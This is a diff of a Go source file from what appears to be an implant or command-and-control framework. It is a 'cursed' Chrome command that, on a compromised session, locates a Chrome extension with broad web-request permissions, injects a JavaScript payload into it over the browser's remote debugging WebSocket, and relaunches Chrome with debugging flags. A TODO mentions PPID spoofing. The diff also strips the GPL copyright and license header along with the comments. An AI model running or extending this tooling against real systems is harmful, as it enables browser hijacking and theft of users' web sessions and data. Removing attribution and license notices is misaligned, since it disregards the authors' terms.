@@ -1,22 +1,5 @@
 package cursed
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2022  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"context"
@@ -50,7 +33,6 @@ var (
 	cursedChromePermissionsAlt = []string{overlord.AllHTTP, overlord.AllHTTPS, overlord.WebRequest, overlord.WebRequestBlocking}
 )
 
-// CursedChromeCmd - Execute a .NET assembly in-memory.
 func CursedChromeCmd(cmd *cobra.Command, con *console.PhantomClient, args []string) {
 	session := con.ActiveTarget.GetSessionInteractive()
 	if session == nil {
@@ -83,8 +65,6 @@ func CursedChromeCmd(cmd *cobra.Command, con *console.PhantomClient, args []stri
 		con.PrintErrorf("%s\n", err)
 		return
 	}
-	// There is one alternative set of permissions that we can use if we don't find an extension
-	// with all the proper permissions.
 	if chromeExt == nil {
 		chromeExt, err = overlord.FindExtensionWithPermissions(curse, cursedChromePermissionsAlt)
 		if err != nil {
@@ -97,8 +77,6 @@ func CursedChromeCmd(cmd *cobra.Command, con *console.PhantomClient, args []stri
 		con.PrintInfof("Found viable Chrome extension %s (%s)\n", console.StyleBold.Render(chromeExt.Title), chromeExt.ID)
 		con.PrintInfof("Injecting payload ... ")
 		cmd, _, _ := overlord.GetChromeContext(chromeExt.WebSocketDebuggerURL, curse)
-		// extCtxTimeout, cancel := context.WithTimeout(cmd, 10*time.Second)
-		// defer cancel()
 		_, err = overlord.ExecuteJS(cmd, chromeExt.WebSocketDebuggerURL, chromeExt.ID, string(payload))
 		if err != nil {
 			con.PrintErrorf("%s\n", err)
@@ -196,8 +174,6 @@ func startCursedChromeProcess(isEdge bool, session *clientpb.Session, cmd *cobra
 		args = append(args, cargs...)
 	}
 
-	// Execute the Chrome process with the extra flags
-	// TODO: PPID spoofing, etc.
 	chromeExec, err := con.Rpc.Execute(context.Background(), &phantompb.ExecuteReq{
 		Request: con.ActiveTarget.Request(cmd),
 		Path:    chromeExePath,
@@ -351,7 +327,6 @@ func findChromeExecutablePath(isEdge bool, session *clientpb.Session, cmd *cobra
 		return "", ErrChromeExecutableNotFound
 
 	case "darwin":
-		// AFAIK Chrome only installs to this path on macOS
 		defaultChromePath := "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"
 		if isEdge {
 			defaultChromePath = "/Applications/Microsoft Edge.app/Contents/MacOS/Microsoft Edge"
@@ -402,11 +377,11 @@ func findChromeExecutablePath(isEdge bool, session *clientpb.Session, cmd *cobra
 
 func isChromeProcess(executable string) bool {
 	chromeProcessNames := []string{
-		"chrome",           // Linux
-		"google-chrome",    // Linux
-		"chromium-browser", // Linux
-		"chrome.exe",       // Windows
-		"Google Chrome",    // Darwin
+		"chrome",
+		"google-chrome",
+		"chromium-browser",
+		"chrome.exe",
+		"Google Chrome",
 	}
 	for _, suffix := range chromeProcessNames {
 		if strings.HasSuffix(executable, suffix) {
